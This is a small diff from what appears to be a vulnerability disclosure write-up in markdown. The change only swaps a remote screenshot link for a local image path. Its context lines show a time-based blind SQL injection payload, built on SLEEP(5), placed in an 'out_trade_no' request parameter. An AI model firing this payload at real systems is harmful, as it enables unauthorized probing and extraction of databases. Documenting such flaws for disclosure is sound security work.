@@ -23,4 +23,4 @@ Connection: close
 out_trade_no=' AND (SELECT 8078 FROM (SELECT(SLEEP(5)))eEcA) AND 'aEmC'='aEmC
 ```
 
-![image-20240610144912193](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202406101449253.png)
+![image-20240610144912193](images/chX8F202406101449253.png)
